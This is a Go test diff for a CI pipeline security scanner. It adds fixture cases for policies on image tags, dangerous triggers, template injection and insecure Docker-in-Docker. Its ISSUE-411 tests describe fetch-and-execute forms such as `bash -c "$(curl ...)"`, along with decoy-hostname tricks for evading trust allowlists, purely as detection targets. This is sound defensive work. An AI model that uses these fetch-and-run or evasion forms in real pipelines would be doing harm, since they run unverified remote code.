@@ -2,6 +2,7 @@ package policies_test
 
 import (
 	"context"
+	"encoding/json"
 	"fmt"
 	"os"
 	"path/filepath"
@@ -11,245 +12,24 @@ import (
 	"strings"
 	"testing"
 
-	"gopkg.in/yaml.v2"
-
 	"github.com/getplumber/plumber/finding/identity"
 	githubpkg "github.com/getplumber/plumber/github"
 	opaengine "github.com/getplumber/plumber/internal/engine/opa"
 	"github.com/getplumber/plumber/internal/ir"
+	"github.com/getplumber/plumber/internal/testsupport/pipelines"
 	"github.com/getplumber/plumber/policies"
+	"github.com/getplumber/plumber/utils"
 )
 
-// reservedTopLevelKeys are GitLab CI top-level keys that must not be
-// interpreted as jobs by the mini-parser below.
-var reservedTopLevelKeys = map[string]struct{}{
-	"stages":        {},
-	"variables":     {},
-	"default":       {},
-	"include":       {},
-	"workflow":      {},
-	"image":         {},
-	"services":      {},
-	"before_script": {},
-	"after_script":  {},
-	"cache":         {},
-}
+// parseGitLabCI and parseGitHubActions are the shared test-time parsers
+// (internal/testsupport/pipelines), under the names these tests were
+// written with. The fixtures here never need a workflow file path on their
+// jobs, so the GitHub one is called without one.
+var parseGitLabCI = pipelines.ParseGitLabCI
 
-// parseGitLabCI is a deliberately narrow parser that extracts only what the
-// currently ported rules need (jobs + jobs.*.image). It is the test-time
-// substitute for the full collector, which depends on the GitLab API.
-// Limitations: no include/extend resolution, no default image propagation,
-// no variable expansion. Extend as new rules require it.
-func parseGitLabCI(t *testing.T, data []byte) *ir.NormalizedPipeline {
-	t.Helper()
-
-	var raw map[string]any
-	if err := yaml.Unmarshal(data, &raw); err != nil {
-		t.Fatalf("parse yaml: %v", err)
-	}
-
-	var jobs []ir.Job
-	for key, value := range raw {
-		if _, reserved := reservedTopLevelKeys[key]; reserved {
-			continue
-		}
-		section, ok := toStringMap(value)
-		if !ok {
-			continue
-		}
-		job := ir.Job{Name: key}
-		if img, ok := parseImageField(section["image"]); ok {
-			job.Image = &img
-		}
-		if svc := parseServicesField(section["services"]); len(svc) > 0 {
-			job.Services = svc
-		}
-		if vars := parseVariablesField(section["variables"]); len(vars) > 0 {
-			job.Variables = vars
-			// Fixtures are user-authored .gitlab-ci.yml files: every
-			// `variables:` block on a job is the project's own. Mirror
-			// the production collector by exposing them as
-			// LocalVariables too so policies that distinguish "user
-			// wrote this" from merged-in upstream see them.
-			job.LocalVariables = vars
-		}
-		if af, ok := section["allow_failure"].(bool); ok {
-			job.AllowFailure = af
-		}
-		if w, ok := section["when"].(string); ok {
-			job.When = w
-		}
-		if scripts := parseScriptsField(section["script"]); len(scripts) > 0 {
-			job.Scripts = scripts
-		}
-		jobs = append(jobs, job)
-	}
-
-	sort.Slice(jobs, func(i, j int) bool { return jobs[i].Name < jobs[j].Name })
-	return &ir.NormalizedPipeline{Provider: ir.ProviderGitLab, Jobs: jobs}
-}
-
-// parseServicesField accepts the GitLab services polymorphic form:
-// list of strings or list of {name: …} maps.
-func parseServicesField(v any) []ir.Image {
-	list, ok := v.([]any)
-	if !ok {
-		return nil
-	}
-	out := make([]ir.Image, 0, len(list))
-	for _, item := range list {
-		switch s := item.(type) {
-		case string:
-			out = append(out, splitNameTag(s))
-		case map[any]any:
-			m, _ := toStringMap(s)
-			if name, ok := m["name"].(string); ok {
-				out = append(out, splitNameTag(name))
-			}
-		}
-	}
-	return out
-}
-
-// parseScriptsField normalises the GitLab script: block into a list.
-func parseScriptsField(v any) []string {
-	switch s := v.(type) {
-	case string:
-		return []string{s}
-	case []any:
-		out := make([]string, 0, len(s))
-		for _, item := range s {
-			if str, ok := item.(string); ok {
-				out = append(out, str)
-			}
-		}
-		return out
-	}
-	return nil
-}
-
-// parseVariablesField stringifies the variables map for policy consumption.
-func parseVariablesField(v any) map[string]string {
-	m, ok := toStringMap(v)
-	if !ok {
-		return nil
-	}
-	out := make(map[string]string, len(m))
-	for k, val := range m {
-		if s, ok := val.(string); ok {
-			out[k] = s
-			continue
-		}
-		out[k] = fmt.Sprintf("%v", val)
-	}
-	return out
-}
-
-// parseGitHubActions is the GitHub counterpart of parseGitLabCI. It walks
-// workflow `jobs.<name>.container`, which may be either a string shortcut
-// ("alpine:latest") or a map ({"image": "...", ...}), and maps each job to
-// the shared IR so policies remain provider-agnostic.
-// Limitations: `steps[].uses` and matrix strategies are not modeled yet.
 func parseGitHubActions(t *testing.T, data []byte) *ir.NormalizedPipeline {
 	t.Helper()
-
-	var raw map[string]any
-	if err := yaml.Unmarshal(data, &raw); err != nil {
-		t.Fatalf("parse yaml: %v", err)
-	}
-
-	jobsMap, ok := toStringMap(raw["jobs"])
-	if !ok {
-		t.Fatalf("workflow is missing a top-level jobs: mapping")
-	}
-
-	var jobs []ir.Job
-	for name, v := range jobsMap {
-		section, ok := toStringMap(v)
-		if !ok {
-			continue
-		}
-		job := ir.Job{Name: name}
-		if img, ok := parseGitHubContainer(section["container"]); ok {
-			job.Image = &img
-		}
-		if uses := parseGitHubStepsUses(section["steps"]); len(uses) > 0 {
-			job.Uses = uses
-		}
-		if jobUses, ok := section["uses"].(string); ok && jobUses != "" {
-			job.ReusableWorkflowUses = jobUses
-		}
-		jobs = append(jobs, job)
-	}
-
-	sort.Slice(jobs, func(i, j int) bool { return jobs[i].Name < jobs[j].Name })
-	return &ir.NormalizedPipeline{Provider: ir.ProviderGitHub, Jobs: jobs}
-}
-
-// parseGitHubContainer accepts both `container: "name:tag"` and
-// `container: { image: "name:tag" }`.
-func parseGitHubContainer(v any) (ir.Image, bool) {
-	switch c := v.(type) {
-	case string:
-		return splitNameTag(c), true
-	case map[any]any:
-		m, _ := toStringMap(c)
-		if img, ok := m["image"].(string); ok {
-			return splitNameTag(img), true
-		}
-	}
-	return ir.Image{}, false
-}
-
-// toStringMap normalizes the yaml.v2 untyped map form to map[string]any.
-func toStringMap(v any) (map[string]any, bool) {
-	m, ok := v.(map[any]any)
-	if !ok {
-		return nil, false
-	}
-	out := make(map[string]any, len(m))
-	for k, vv := range m {
-		ks, ok := k.(string)
-		if !ok {
-			continue
-		}
-		out[ks] = vv
-	}
-	return out, true
-}
-
-// parseImageField accepts both the `image: "name:tag"` shorthand and the
-// `image: { name: "...", tag: "..." }` long form.
-func parseImageField(v any) (ir.Image, bool) {
-	switch img := v.(type) {
-	case string:
-		return splitNameTag(img), true
-	case map[any]any:
-		m, _ := toStringMap(img)
-		name, _ := m["name"].(string)
-		tag, _ := m["tag"].(string)
-		if name == "" {
-			return ir.Image{}, false
-		}
-		if tag == "" && strings.Contains(name, ":") {
-			// Sometimes the whole reference lands in `name`.
-			return splitNameTag(name), true
-		}
-		return ir.Image{Name: name, Tag: tag}, true
-	default:
-		return ir.Image{}, false
-	}
-}
-
-func splitNameTag(ref string) ir.Image {
-	// Digest form takes precedence: "alpine@sha256:..."
-	if at := strings.Index(ref, "@"); at > 0 {
-		return ir.Image{Name: ref[:at], Digest: ref[at+1:]}
-	}
-	if idx := strings.LastIndex(ref, ":"); idx > 0 {
-		return ir.Image{Name: ref[:idx], Tag: ref[idx+1:]}
-	}
-	return ir.Image{Name: ref}
+	return pipelines.ParseGitHubWorkflow(t, data, "")
 }
 
 // TestIssue102_ImageMutableTag drives the embedded image_mutable_tag policy
@@ -277,6 +57,7 @@ func TestIssue102_ImageMutableTag(t *testing.T) {
 				{"violation_latest.gitlab-ci.yml", []string{"deploy"}},
 				{"violation_wildcards.gitlab-ci.yml", []string{"ci"}},
 				{"clean.gitlab-ci.yml", nil},
+				{"clean_exempt_image.gitlab-ci.yml", []string{"deploy"}},
 			},
 		},
 		{
@@ -287,6 +68,9 @@ func TestIssue102_ImageMutableTag(t *testing.T) {
 				{"violation_latest.workflow.yml", []string{"deploy"}},
 				{"violation_wildcards.workflow.yml", []string{"ci"}},
 				{"clean.workflow.yml", nil},
+				{"clean_exempt_image.workflow.yml", []string{"deploy"}},
+				{"violation_docker_step.workflow.yml", []string{"container-no-tag", "latest-tag", "no-tag"}},
+				{"clean_docker_step.workflow.yml", nil},
 			},
 		},
 	}
@@ -294,6 +78,9 @@ func TestIssue102_ImageMutableTag(t *testing.T) {
 	forbiddenTags := []string{"latest", "dev", "*-alpha"}
 	cfg := map[string]any{
 		"imageMutableTag": map[string]any{"forbiddenTags": forbiddenTags},
+		"containerImageMustNotUseForbiddenTags": map[string]any{
+			"exemptImages": []string{"ghcr.io/my-org/report-tool", "debian"},
+		},
 	}
 
 	engine := opaengine.New()
@@ -311,7 +98,7 @@ func TestIssue102_ImageMutableTag(t *testing.T) {
 				}
 				pipeline := suite.parse(t, data)
 
-				findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+				findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 				if err != nil {
 					t.Fatalf("evaluate: %v", err)
 				}
@@ -385,7 +172,7 @@ func TestIssue509_ExcessivePermissions(t *testing.T) {
 				t.Fatalf("scan: %v", err)
 			}
 
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -417,6 +204,10 @@ func TestIssue414_DangerousTriggers(t *testing.T) {
 	cases := []struct {
 		fixture      string
 		expectedHits []string
+		// line and ref are the finding's: its checkout step's line and the
+		// fork-controlled ref. Checked when set.
+		line int
+		ref  string
 	}{
 		// pull_request_target exploits are owned by ISSUE-804
 		// (pull-request-target-with-head-checkout). ISSUE-802 must
@@ -480,6 +271,58 @@ func TestIssue414_DangerousTriggers(t *testing.T) {
 			fixture:      "violation_author_association_negation.yml",
 			expectedHits: []string{"violation_author_association_negation/handler"},
 		},
+		// #747: the fork commit reaches the checkout through step and job
+		// outputs.
+		{
+			fixture:      "violation_job_output.yml",
+			expectedHits: []string{"violation_job_output/test"},
+			line:         26,
+			ref:          "github.event.workflow_run.head_sha",
+		},
+		{
+			fixture:      "violation_job_output_second_checkout.yml",
+			expectedHits: []string{"violation_job_output_second_checkout/test"},
+			line:         18,
+			ref:          "github.event.workflow_run.head_sha",
+		},
+		{
+			fixture:      "violation_job_output_env.yml",
+			expectedHits: []string{"violation_job_output_env/test"},
+		},
+		{
+			fixture:      "violation_job_output_or_chain.yml",
+			expectedHits: []string{"violation_job_output_or_chain/test"},
+		},
+		{
+			fixture:      "violation_job_output_chained.yml",
+			expectedHits: []string{"violation_job_output_chained/test"},
+		},
+		{
+			fixture:      "violation_step_output.yml",
+			expectedHits: []string{"violation_step_output/test"},
+		},
+		// #747: an output that never holds the fork commit, and a job
+		// guarded to upstream pushes.
+		{
+			fixture:      "clean_job_output_base_sha.yml",
+			expectedHits: nil,
+		},
+		{
+			fixture:      "clean_job_output_compared.yml",
+			expectedHits: nil,
+		},
+		{
+			fixture:      "clean_job_output_same_env_name.yml",
+			expectedHits: nil,
+		},
+		{
+			fixture:      "clean_job_output_push_guard.yml",
+			expectedHits: nil,
+		},
+		{
+			fixture:      "clean_job_output_source_push_guard.yml",
+			expectedHits: nil,
+		},
 	}
 
 	engine := opaengine.New()
@@ -508,7 +351,7 @@ func TestIssue414_DangerousTriggers(t *testing.T) {
 				t.Fatalf("scan: %v", err)
 			}
 
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -519,6 +362,9 @@ func TestIssue414_DangerousTriggers(t *testing.T) {
 					continue
 				}
 				hits = append(hits, f.Job)
+				if tc.line != 0 && (f.Line != tc.line || f.Subject != tc.ref) {
+					t.Errorf("%s: finding on line %d for %q, want line %d for %q", tc.fixture, f.Line, f.Subject, tc.line, tc.ref)
+				}
 			}
 			sort.Strings(hits)
 			expected := append([]string(nil), tc.expectedHits...)
@@ -600,6 +446,76 @@ func TestIssue206_TemplateInjection(t *testing.T) {
 			fixture:      "violation_tojson_unquoted_heredoc.yml",
 			expectedHits: []string{"violation_tojson_unquoted_heredoc/bad"},
 		},
+		{
+			// A pull request field in a workflow no pull request runs is
+			// empty, and a comparison is a boolean: a constant, no finding.
+			fixture:      "clean_constant_on_push.yml",
+			expectedHits: nil,
+		},
+		{
+			// The same expression once a pull request runs the workflow.
+			fixture:      "violation_head_ref_on_pull_request_and_push.yml",
+			expectedHits: []string{"violation_head_ref_on_pull_request_and_push/generate"},
+		},
+		{
+			// A comparison or contains() over a free-text field expands
+			// to true or false, which carries no payload (#624).
+			fixture:      "clean_boolean_expression.yml",
+			expectedHits: nil,
+		},
+		{
+			// The boolean forms GitHub was seen to expand to true or
+			// false over every payload (#624).
+			fixture:      "clean_boolean_forms.yml",
+			expectedHits: nil,
+		},
+		{
+			// && and || expand to an operand: the field itself reaches
+			// the script (#624). Must fire on every job.
+			fixture: "violation_boolean_operand.yml",
+			expectedHits: []string{
+				"violation_boolean_operand/and_operand",
+				"violation_boolean_operand/call_argument",
+				"violation_boolean_operand/comparison_or_operand",
+				"violation_boolean_operand/contains_and_operand",
+				"violation_boolean_operand/deep_index",
+				"violation_boolean_operand/deep_nesting",
+				"violation_boolean_operand/group_operand",
+				"violation_boolean_operand/index_field",
+				"violation_boolean_operand/index_expression",
+				"violation_boolean_operand/index_last_field",
+				"violation_boolean_operand/index_number",
+				"violation_boolean_operand/paren_field",
+				"violation_boolean_operand/operand_or_false",
+				"violation_boolean_operand/or_operand",
+			},
+		},
+		{
+			// An index holding a literal reads the field it names.
+			fixture:      "violation_index_field.yml",
+			expectedHits: []string{"violation_index_field/bad"},
+		},
+		{
+			// The left operand of && only comes out when it is empty (#624).
+			fixture:      "clean_and_left_operand.yml",
+			expectedHits: nil,
+		},
+		{
+			// The last operand of an && chain still reaches the script.
+			fixture: "violation_and_operand.yml",
+			expectedHits: []string{
+				"violation_and_operand/and_after_or",
+				"violation_and_operand/argument_before_and",
+				"violation_and_operand/both_sides",
+				"violation_and_operand/group_in_or",
+				"violation_and_operand/index_with_and",
+				"violation_and_operand/last_of_chain",
+				"violation_and_operand/or_after_and",
+				"violation_and_operand/or_before_and",
+				"violation_and_operand/right_of_and",
+				"violation_and_operand/right_of_group",
+			},
+		},
 	}
 
 	engine := opaengine.New()
@@ -628,7 +544,7 @@ func TestIssue206_TemplateInjection(t *testing.T) {
 				t.Fatalf("scan: %v", err)
 			}
 
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -694,7 +610,7 @@ func TestIssue208_InsecureCommands(t *testing.T) {
 				t.Fatalf("scan: %v", err)
 			}
 
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -721,7 +637,7 @@ func TestIssue208_InsecureCommands(t *testing.T) {
 // severity depends on whether `.git` is packed into an artifact (B):
 //   - A ∧ B  → ISSUE-310 (high): the demonstrable ArtiPACKED leak.
 //   - A ∧ ¬B → ISSUE-307 (low): latent hygiene.
-//   - ¬A     → nothing (credentials disabled).
+//   - ¬A     → nothing (credentials disabled, or a v1 checkout, #699).
 //
 // expectedCodes lists the ISSUE codes each fixture must produce.
 func TestIssue307_Artipacked(t *testing.T) {
@@ -753,6 +669,18 @@ func TestIssue307_Artipacked(t *testing.T) {
 			fixture:       "clean_credentials_disabled_quoted.yml",
 			expectedCodes: nil,
 		},
+		{
+			fixture:       "clean_checkout_v1.yml",
+			expectedCodes: nil,
+		},
+		{
+			fixture:       "clean_checkout_v1_no_upload.yml",
+			expectedCodes: nil,
+		},
+		{
+			fixture:       "low_checkout_v1_sha.yml",
+			expectedCodes: []string{"ISSUE-307"},
+		},
 	}
 
 	engine := opaengine.New()
@@ -781,7 +709,7 @@ func TestIssue307_Artipacked(t *testing.T) {
 				t.Fatalf("scan: %v", err)
 			}
 
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -827,6 +755,7 @@ func TestIssue103_ImagePinnedByDigest(t *testing.T) {
 			fixtures: []fixture{
 				{"violation_tagged.gitlab-ci.yml", []string{"build", "deploy"}},
 				{"clean_pinned.gitlab-ci.yml", nil},
+				{"clean_exempt_image.gitlab-ci.yml", []string{"deploy", "report-release"}},
 			},
 		},
 		{
@@ -836,13 +765,19 @@ func TestIssue103_ImagePinnedByDigest(t *testing.T) {
 			fixtures: []fixture{
 				{"violation_tagged.workflow.yml", []string{"build"}},
 				{"clean_pinned.workflow.yml", nil},
+				{"clean_exempt_image.workflow.yml", []string{"deploy", "report-release"}},
+				{"violation_docker_step.workflow.yml", []string{"docker-ghcr", "docker-no-tag", "docker-tag"}},
+				{"clean_docker_step_digest.workflow.yml", nil},
 			},
 		},
 	}
 
 	cfg := map[string]any{
+		// An exemption covers an exempt image on a forbidden tag only.
+		"imageMutableTag": map[string]any{"forbiddenTags": []string{"latest"}},
 		"containerImageMustNotUseForbiddenTags": map[string]any{
 			"mustBePinnedByDigest": true,
+			"exemptImages":         []string{"ghcr.io/my-org/report-tool", "debian"},
 		},
 	}
 
@@ -861,7 +796,7 @@ func TestIssue103_ImagePinnedByDigest(t *testing.T) {
 				}
 				pipeline := suite.parse(t, data)
 
-				findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+				findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 				if err != nil {
 					t.Fatalf("evaluate: %v", err)
 				}
@@ -893,12 +828,66 @@ func TestIssue412_DockerInDocker(t *testing.T) {
 	}, nil)
 }
 
-// TestIssue413_DockerInDockerInsecure flags DinD with TLS disabled.
+// TestIssue413_DockerInDockerInsecure flags DinD with an insecure daemon: TLS
+// switched off, the daemon on the plain-TCP port, or both.
+//
+// Each of the three violation fixtures renders a different branch of
+// _insecure_detail, and the rendered sentence is asserted rather than only the
+// job it lands on. The combined branch is the one that historically joined its
+// two clauses with a semicolon, which the message lint's rule 3 now forbids:
+// until these fixtures existed, no message from that branch reached the lint,
+// so a semicolon could have come back unnoticed (PR #484 review). Asserting
+// the sentences here also means all four branches, the fallback included by
+// exhaustion, are accounted for.
 func TestIssue413_DockerInDockerInsecure(t *testing.T) {
 	runGitLabPolicyCases(t, "ISSUE-413", []policyCase{
 		{"violation_tls_disabled.gitlab-ci.yml", []string{"docker-build"}},
+		{"violation_tls_disabled_and_host.gitlab-ci.yml", []string{"docker-build"}},
+		{"violation_host_only.gitlab-ci.yml", []string{"docker-build"}},
 		{"clean_tls_enabled.gitlab-ci.yml", nil},
 	}, nil)
+
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	for _, tc := range []struct{ fixture, wantMessage string }{
+		{
+			"violation_tls_disabled.gitlab-ci.yml",
+			"Job `docker-build` runs Docker-in-Docker with an insecure daemon: the `DOCKER_TLS_CERTDIR` variable is empty, so TLS is off.",
+		},
+		{
+			"violation_tls_disabled_and_host.gitlab-ci.yml",
+			"Job `docker-build` runs Docker-in-Docker with an insecure daemon: the `DOCKER_TLS_CERTDIR` variable is empty and `DOCKER_HOST` uses the non-TLS port 2375 (`tcp://docker:2375`).",
+		},
+		{
+			"violation_host_only.gitlab-ci.yml",
+			"Job `docker-build` runs Docker-in-Docker with an insecure daemon: the `DOCKER_HOST` variable uses the non-TLS port 2375 (`tcp://docker:2375`).",
+		},
+	} {
+		t.Run(tc.fixture+"/message", func(t *testing.T) {
+			data, err := os.ReadFile(filepath.Join("testdata", "ISSUE-413", "gitlab", tc.fixture))
+			if err != nil {
+				t.Fatalf("read fixture: %v", err)
+			}
+			findings, err := evaluateStrict(engine, context.Background(), parseGitLabCI(t, data), nil)
+			if err != nil {
+				t.Fatalf("evaluate: %v", err)
+			}
+			var got []string
+			for _, f := range findings {
+				if f.Code == "ISSUE-413" {
+					got = append(got, f.Message)
+				}
+			}
+			if len(got) != 1 {
+				t.Fatalf("expected exactly 1 ISSUE-413 finding, got %d: %v", len(got), got)
+			}
+			if got[0] != tc.wantMessage {
+				t.Errorf("message =\n\t%q\nwant\n\t%q", got[0], tc.wantMessage)
+			}
+		})
+	}
 }
 
 // TestIssue203_DebugTrace flags jobs enabling CI_DEBUG_TRACE.
@@ -938,6 +927,13 @@ func TestIssue411_UnverifiedScripts(t *testing.T) {
 		// substitution ("$(curl ...)") is a real fetch and must fire
 		// despite the leading echo — the exemption checks the raw line.
 		{"violation_echo_quoted_curl_subst.gitlab-ci.yml", []string{"exfil"}},
+		// A shell reading a fetched script through process substitution
+		// (the Codecov bash uploader) or command substitution (the
+		// Homebrew installer) runs it as surely as a pipe does.
+		{"violation_shell_reads_fetched_script.gitlab-ci.yml", []string{"brew", "codecov"}},
+		// Substitution feeding something other than a shell, or sitting
+		// inside a quoted string, is not a fetch-and-execute.
+		{"clean_substitution_without_shell.gitlab-ci.yml", nil},
 		{"clean_checksum.gitlab-ci.yml", nil},
 		// Regression for issue #236: echo/printf of in-workflow data
 		// piped into an interpreter is not a remote fetch.
@@ -947,6 +943,11 @@ func TestIssue411_UnverifiedScripts(t *testing.T) {
 		// FP guards: heredoc-to-shell is operator-authored in-tree
 		// content, exempt only when there's no download on the line.
 		{"clean_heredoc_to_shell.gitlab-ci.yml", nil},
+		// The finding needs a network fetch whose body an interpreter
+		// runs: a local pipe, a localhost fetch, a repository file run in
+		// a container or a fetched body parsed as data is no finding.
+		{"clean_local_pipes.gitlab-ci.yml", nil},
+		{"violation_network_fetch_forms.gitlab-ci.yml", []string{"poetry_env_prefix", "stdin_args", "sudo_flags", "through_a_filter", "variable_url"}},
 	}, nil)
 }
 
@@ -969,6 +970,371 @@ func TestIssue411_UnverifiedScripts_TrustedBareHostname(t *testing.T) {
 		// still fire. Trust scopes to the curl/wget target.
 		{"violation_trusted_hostname_decoy_in_echo.gitlab-ci.yml", []string{"install"}},
 	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_TrustedCommandSubstitution is a regression
+// pinning that the trustedUrls exemption also applies to the command-
+// substitution form (`bash -c "$(curl ...)"`, the Homebrew/Docker installer
+// idiom), which fetches its URL from inside a quoted substitution that
+// _visible_line strips for every other pattern.
+func TestIssue411_UnverifiedScripts_TrustedCommandSubstitution(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"https://get.docker.com/*"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		// Allowlisted host via command substitution: must not fire.
+		{"clean_trusted_command_substitution.gitlab-ci.yml", nil},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_CommandSubstitutionShellFlags is a
+// regression pinning that shell flags between the interpreter and `-c`
+// must not evade the command-substitution rule, mirroring the process-
+// substitution rule's own flag allowance. This covers a separate `-c`
+// token (`bash -eu -c ...`) and `-c` bundled anywhere in a single flag
+// token, trailing (`bash -euc ...`) or not (`bash -ce ...`, `-uce`,
+// `-xce`): bash, sh, zsh, dash and ksh all read `c` anywhere in a
+// short-flag bundle as "a command string follows", not only when it is
+// the bundle's last letter. A bundle carrying no `c` at all (`-eu`) is
+// a different, unrelated set of flags and stays out of this rule.
+func TestIssue411_UnverifiedScripts_CommandSubstitutionShellFlags(t *testing.T) {
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_command_substitution_with_flags.gitlab-ci.yml", []string{
+			"flags_short", "flags_long", "flags_bundled", "flags_bundled_trailing_c",
+			"flags_bundled_c_not_trailing", "flags_bundled_u_then_c_then_e", "flags_bundled_x_then_c_then_e",
+		}},
+		{"clean_bundled_flag_without_c.gitlab-ci.yml", nil},
+	}, nil)
+}
+
+// TestIssue411_UnverifiedScripts_CommandSubstitutionTrustScopedToSubstitution
+// is a regression pinning that the command-substitution trust scan reads
+// only the text inside the $( ... ) span: a trailing comment naming an
+// unrelated host must not defeat an allowlisted fetch, and an untrusted
+// fetch inside the substitution must still fire despite the same comment.
+func TestIssue411_UnverifiedScripts_CommandSubstitutionTrustScopedToSubstitution(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"https://get.docker.com/*"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"clean_trusted_command_substitution_trailing_comment.gitlab-ci.yml", nil},
+		{"violation_untrusted_command_substitution_trailing_comment.gitlab-ci.yml", []string{"install"}},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_CommandSubstitutionTrustEveryFetchSubstitution
+// is a regression pinning that the command-substitution trust decision
+// reads EVERY fetch-bearing substitution on the line, not just the first
+// substitution it finds: a decoy substitution that only mentions a
+// trusted host as plain text must not grant trust for a real fetch
+// elsewhere on the line, a second untrusted fetch substitution must not
+// be covered by a trusted one earlier on the line, a substitution that
+// fetches nothing must not block trust for an actually-trusted fetch
+// substitution elsewhere, and a fetch nested inside another substitution
+// must still fire when its own target is untrusted.
+func TestIssue411_UnverifiedScripts_CommandSubstitutionTrustEveryFetchSubstitution(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			// The bare "get.docker.com" pattern is included so a decoy
+			// substitution's bare-hostname text (no scheme, no path) is
+			// itself a trust match if a span scan ever reads it as the
+			// fetch target: this proves the decoy is excluded because it
+			// fetches nothing, not because its text happens to miss an
+			// unrelated trust pattern.
+			"trustedUrls": []string{"https://get.docker.com/*", "get.docker.com"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_decoy_substitution_before_trusted_fetch.gitlab-ci.yml", []string{"install"}},
+		{"violation_two_fetch_substitutions_one_untrusted.gitlab-ci.yml", []string{"install"}},
+		{"clean_trusted_fetch_with_nonfetch_substitution.gitlab-ci.yml", nil},
+		{"violation_nested_command_substitution.gitlab-ci.yml", []string{"install"}},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_TrustReadsOnlyTheFetchCommandsOwnText is
+// a regression pinning that the command-substitution trust scan reads
+// each fetch command's own text, from the curl/wget word up to the next
+// `;`, `|`, `&` or the end of the substitution, never text elsewhere in
+// the span: a decoy `echo` of a trusted host does not launder a real
+// fetch to an untrusted (or unresolvable) target that follows it, and an
+// unrelated `echo` before a genuinely trusted fetch does not defeat it.
+// Raw IPv4 targets are part of this same extraction, so a fetch whose
+// only visible target is an IP is read on that IP, not ignored.
+func TestIssue411_UnverifiedScripts_TrustReadsOnlyTheFetchCommandsOwnText(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"firebase.tools", "https://get.docker.com/*"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_decoy_echo_then_untrusted_ip_fetch.gitlab-ci.yml", []string{"install"}},
+		{"clean_trusted_fetch_with_unrelated_echo_before_it.gitlab-ci.yml", nil},
+		{"violation_fetch_target_unresolvable.gitlab-ci.yml", []string{"install"}},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_VisibleSinkTrustScopedToFetchCommand is a
+// regression for the visible-line sink family reading its trust decision
+// off the whole line instead of off each curl/wget command's own text,
+// the same bug the substitution family already guards against above. A
+// decoy hostname mentioned elsewhere on the line, whether in a leading
+// echo or trailing after the pipe, must never grant trust to an
+// untrusted fetch that runs right next to it, including one whose own
+// visible target is a raw IP, or one whose real target is hidden behind
+// a shell variable with only the decoy left in plain, unquoted text.
+func TestIssue411_UnverifiedScripts_VisibleSinkTrustScopedToFetchCommand(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"firebase.tools"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_visible_trust_scoped_to_fetch_command.gitlab-ci.yml", []string{
+			"decoy_echo_then_untrusted_ip", "decoy_echo_then_untrusted_host", "decoy_after_pipe_real_target_in_variable",
+		}},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_VisibleSinkTrustNotDefeatedByUnrelatedToken
+// is the false-positive half of the same fix: a genuinely trusted
+// curl|bash must stay suppressed even when an unrelated hostname token
+// rides later on the same line, outside the fetch command's own text
+// (the piped shell's own argument, past the pipe that ends the fetch
+// command).
+func TestIssue411_UnverifiedScripts_VisibleSinkTrustNotDefeatedByUnrelatedToken(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"https://get.trusted.io/*"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"clean_trusted_visible_fetch_with_unrelated_token_after.gitlab-ci.yml", nil},
+	}, cfg)
+}
+
+// TestIssue411_UnverifiedScripts_TrustIsOverTheUnionOfBothFetchKinds is a
+// regression pinning that a trusted fetch of one kind (a visible-line
+// pipe, or a command-substitution fetch) never suppresses an untrusted
+// fetch of the other kind on the same line: the trust decision is made
+// per sink, and a line carrying both kinds is exempt only when both of
+// them are themselves trusted.
+func TestIssue411_UnverifiedScripts_TrustIsOverTheUnionOfBothFetchKinds(t *testing.T) {
+	cfg := map[string]any{
+		"unverifiedScripts": map[string]any{
+			"trustedUrls": []string{"https://get.docker.com/*"},
+		},
+	}
+	runGitLabPolicyCases(t, "ISSUE-411", []policyCase{
+		{"violation_mixed_trusted_substitution_and_untrusted_pipe.gitlab-ci.yml", []string{"install"}},
+		{"violation_mixed_untrusted_substitution_and_trusted_pipe.gitlab-ci.yml", []string{"install"}},
+		{"clean_mixed_line_both_kinds_trusted.gitlab-ci.yml", nil},
+	}, cfg)
+}
+
